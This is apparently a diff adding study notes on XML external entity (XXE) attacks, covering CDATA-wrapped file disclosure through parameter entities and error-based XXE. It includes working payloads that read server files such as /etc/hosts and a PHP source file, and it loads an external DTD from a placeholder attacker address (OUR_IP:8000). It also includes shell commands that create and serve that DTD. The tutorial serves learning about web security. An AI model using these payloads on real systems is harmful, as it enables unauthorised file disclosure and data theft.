@@ -196,3 +196,79 @@ This no longer works on modern web servers such as **Apache**, as they protect a
 
 ## Advanced Exfiltration with CDATA
 
+To output data that does not conform to the XML format, we can wrap the content of external file reference with a `CDATA` tag (e.g. `<![CDATA[ FILE_CONTENT ]]>`). This way, XML parser would consider this part raw data.
+
+We should:
+1. Define a `begin` internal entity with `<![CDATA[`
+2. An `end` internal entity with `]]>`
+3. Place our external entity file in between
+
+```xml
+<!DOCTYPE email [
+  <!ENTITY begin "<![CDATA[">
+  <!ENTITY file SYSTEM "file:///var/www/html/submitDetails.php">
+  <!ENTITY end "]]>">
+  <!ENTITY joined "&begin;&file;&end;">
+]>
+```
+
+```ad-warning
+We can't reference the `&joined;` entity because XML prevents **joining internal and external entities**.
+```
+
+To bypass the limitation, we can utilize **XML Parameter Entities**, a special type of entity that starts with a `%` character and can only be used within the DTD.
+
+**Why do we use XML Parameter Entities?**
+
+If we reference them from an external source (e.g. our own server), all of them would be considered as external and can be joined
+
+```xml
+<!ENTITY joined "%begin;%file;%end;">
+```
+
+```sh
+echo '<!ENTITY joined "%begin;%file;%end;">' > xxe.dtd
+python3 -m http.server 8000
+```
+
+Now, we can reference our external entity (`xxe.dtd`) and then print `&joined;` entity we defined.
+
+```xml
+<!DOCTYPE email [
+  <!ENTITY % begin "<![CDATA["> <!-- prepend the beginning of the CDATA tag -->
+  <!ENTITY % file SYSTEM "file:///var/www/html/submitDetails.php"> <!-- reference external file -->
+  <!ENTITY % end "]]>"> <!-- append the end of the CDATA tag -->
+  <!ENTITY % xxe SYSTEM "http://OUR_IP:8000/xxe.dtd"> <!-- reference our external DTD -->
+  %xxe;
+]>
+...
+<email>&joined;</email> <!-- reference the &joined; entity to print the file content -->
+```
+
+![[XXE - CDATA Advanced File Disclosure.png]]
+
+## Error Based XXE
+
+We may encounter a web application that might not write any output, so we cannot control any of the XML input entities to write its content. We would be **blind** to the XML output.
+
+If the app displays runtime errors (e.g. PHP errors) and does not have exception handling for the XML input, we can use this flaw to read the output of the XXE exploit.
+
+```xml
+<!ENTITY % file SYSTEM "file:///etc/hosts">
+<!ENTITY % error "<!ENTITY content SYSTEM '%nonExistingEntity;/%file;'>">
+```
+
+Now, we can call our external DTD script, and then reference the `error` entity, as follows:
+
+```xml
+<!DOCTYPE email [ 
+  <!ENTITY % remote SYSTEM "http://OUR_IP:8000/xxe.dtd">
+  %remote;
+  %error;
+]>
+```
+
+---
+
+# Blind Data Exfiltration
+
